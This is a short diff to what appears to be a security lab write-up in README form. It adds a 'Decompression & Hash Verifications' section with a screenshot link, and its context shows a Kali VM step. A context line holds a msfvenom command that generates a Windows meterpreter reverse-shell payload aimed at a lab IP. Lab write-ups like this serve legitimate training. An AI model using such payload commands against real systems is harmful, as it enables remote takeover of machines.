@@ -366,3 +366,9 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 <h3> Screenshot of the ls -la command on the Kali VM outside of the Metasploit terminal </h3>
 <img width="993" height="647" alt="image" src="https://github.com/user-attachments/assets/484732c7-4f0b-445e-945f-ac967baaf78d" />
 
+<h1> Task 3: Decompression & Hash Verifications </h1>
+
+
+
+<h2> ZIP </h2>
+<img width="1316" height="624" alt="image" src="https://github.com/user-attachments/assets/0ad5c6d2-5e26-48a6-81d6-04200d9e1adf" />
